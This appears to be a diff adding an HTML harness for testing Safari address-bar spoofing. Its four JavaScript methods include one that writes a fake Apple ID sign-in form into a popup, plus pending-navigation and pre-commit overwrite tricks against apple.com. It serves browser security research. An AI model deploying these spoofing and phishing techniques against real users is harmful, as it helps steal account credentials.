@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Real Address-Bar Spoof Tests</title>
+<style>
+ body{margin:0;font-family:-apple-system,sans-serif;background:#111;color:#eee;padding:16px}
+ h2{color:#ff6b6b;margin-top:0}
+ .note{color:#999;font-size:13px}
+ button{padding:12px 16px;border:none;border-radius:10px;font-size:14px;font-weight:600;color:#fff;width:100%;max-width:520px;margin:6px 0;cursor:pointer}
+</style>
+</head>
+<body>
+<h2>Real Safari URL-Bar Spoof</h2>
+<p class="note">Goal: make the <b>real Safari address bar</b> display a trusted domain while attacker content renders. Watch the actual URL bar (not page content).</p>
+
+<button style="background:#e63946" onclick="m1()">M1: about:blank popup + document.write</button>
+<button style="background:#d62828" onclick="m3()">M3: Pending-nav to apple.com then window.stop()</button>
+<button style="background:#a4161a" onclick="m4()">M4: Slow trusted nav, inject before commit</button>
+<button style="background:#6a040f" onclick="m5()">M5: open popup to apple.com, overwrite via opener</button>
+
+<p class="note" id="log" style="white-space:pre-wrap;font-family:monospace;margin-top:14px"></p>
+
+<script>
+var L=document.getElementById('log');
+function l(m){L.textContent+=m+'\n';}
+
+// M1: open blank popup (inherits opener origin / shows about:blank), write phishing.
+// If the popup's real URL bar shows the opener's domain or stays hidden while our
+// content renders -> address-bar spoof.
+function m1(){
+  l('M1: opening about:blank popup + document.write');
+  var w=window.open('about:blank','_blank');
+  if(!w){ l('  popup blocked - allow popups'); return; }
+  w.document.open();
+  w.document.write('<!doctype html><html><head><meta name=viewport content="width=device-width"><title>Apple ID</title></head>'
+    +'<body style="font-family:-apple-system;padding:24px">'
+    +'<h2 style="color:#111">Sign in to Apple ID</h2>'
+    +'<p style="color:#555">Check the REAL URL bar of THIS tab. What domain does it show?</p>'
+    +'<input placeholder="Apple ID" style="display:block;width:100%;padding:10px;margin:8px 0;font-size:16px">'
+    +'<input placeholder="Password" type=password style="display:block;width:100%;padding:10px;margin:8px 0;font-size:16px">'
+    +'</body></html>');
+  w.document.close();
+  l('  wrote phishing page. Check popup URL bar.');
+}
+
+// M3: start navigating the TOP frame to a trusted host, then immediately stop().
+// If Safari optimistically shows the trusted URL in the bar while our DOM stays,
+// that's the classic pending-navigation spoof.
+function m3(){
+  l('M3: location->apple.com then window.stop() in 40ms');
+  try {
+    window.location.href = 'https://www.apple.com/';
+    setTimeout(function(){
+      try { window.stop(); l('  stopped. Does bar show apple.com but page is still this?'); }
+      catch(e){ l('  stop err: '+e.message); }
+    }, 40);
+  } catch(e){ l('  nav err: '+e.message); }
+}
+
+// M4: open popup to a slow-loading trusted URL, then overwrite its document
+// before it commits (same timing race, popup variant).
+function m4(){
+  l('M4: popup to slow apple.com path, overwrite pre-commit');
+  var w=window.open('https://www.apple.com/shop/'+Array(50).join('x')+'/slow','_blank');
+  if(!w){ l('  popup blocked'); return; }
+  var tries=0;
+  var iv=setInterval(function(){
+    tries++;
+    try {
+      w.document.open();
+      w.document.write('<h2 style="font-family:-apple-system;padding:24px">If bar shows apple.com here = spoof</h2>');
+      w.document.close();
+      l('  overwrote at try '+tries);
+      clearInterval(iv);
+    } catch(e){
+      if(tries>40){ clearInterval(iv); l('  gave up (cross-origin blocked overwrite = secure)'); }
+    }
+  }, 50);
+}
+
+// M5: open popup to apple.com, after load try to reach back via opener and write.
+function m5(){
+  l('M5: popup apple.com, attempt opener overwrite after load');
+  var w=window.open('https://www.apple.com/','_blank');
+  if(!w){ l('  popup blocked'); return; }
+  setTimeout(function(){
+    try {
+      w.document.body.innerHTML='<h2>overwritten</h2>';
+      l('  SUCCESS overwrote cross-origin doc -> MAJOR bug');
+    } catch(e){
+      l('  blocked: '+e.message+' (expected secure)');
+    }
+  }, 2500);
+}
+</script>
+</body>
+</html>
